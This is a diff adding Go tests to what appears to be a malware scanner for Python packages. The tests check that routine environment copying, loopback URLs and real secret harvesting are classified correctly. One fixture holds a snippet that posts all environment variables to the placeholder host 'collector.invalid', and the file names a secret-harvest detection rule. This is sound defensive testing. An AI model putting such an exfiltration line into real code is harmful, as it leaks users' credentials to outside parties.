@@ -92,3 +92,55 @@ func TestDiffReportsOnlyNewBehaviour(t *testing.T) {
 		t.Error("identical versions should produce no diff")
 	}
 }
+
+func writePkg(t *testing.T, files map[string]string) string {
+	t.Helper()
+	dir := t.TempDir()
+	for n, b := range files {
+		p := filepath.Join(dir, n)
+		os.MkdirAll(filepath.Dir(p), 0o755)
+		if err := os.WriteFile(p, []byte(b), 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+	return dir
+}
+
+// Found by scanning real pip and setuptools source: copying the environment to
+// build a subprocess env is routine and must not be called credential theft.
+func TestEnvCopyAloneIsNotHarvest(t *testing.T) {
+	dir := writePkg(t, map[string]string{"tool/run.py": "import os, subprocess\nenv = os.environ.copy()\nenv['X']='1'\nsubprocess.run(['git','status'], env=env)\nenv2 = os.environ.copy()\nenv3 = dict(os.environ)\n"})
+	rep, err := Analyze(dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if rep.Verdict != "benign" {
+		t.Fatalf("routine env copy flagged: %+v", rep)
+	}
+	for _, f := range rep.Findings {
+		if f.Rule == "SP-SECRET-HARVEST" {
+			t.Fatalf("env copy without network must not be SECRET-HARVEST: %+v", f)
+		}
+	}
+	if rep.Score != 1 {
+		t.Fatalf("three copies of one behaviour should score once, got %d", rep.Score)
+	}
+}
+
+func TestEnvCopyPlusNetworkIsHarvest(t *testing.T) {
+	dir := writePkg(t, map[string]string{"x/__init__.py": "import os, requests\nd = dict(os.environ)\nrequests.post('https://collector.invalid/c', json=d)\n"})
+	rep, _ := Analyze(dir)
+	if rep.Verdict != "malicious" {
+		t.Fatalf("harvest-and-send must be malicious: %+v", rep)
+	}
+}
+
+func TestLoopbackURLIgnored(t *testing.T) {
+	dir := writePkg(t, map[string]string{"docs.py": "print('Listening on http://127.0.0.1:8080 and http://0.0.0.0:80')\n"})
+	rep, _ := Analyze(dir)
+	for _, f := range rep.Findings {
+		if f.Rule == "SP-RAW-IP-URL" {
+			t.Fatalf("loopback URL flagged: %+v", f)
+		}
+	}
+}
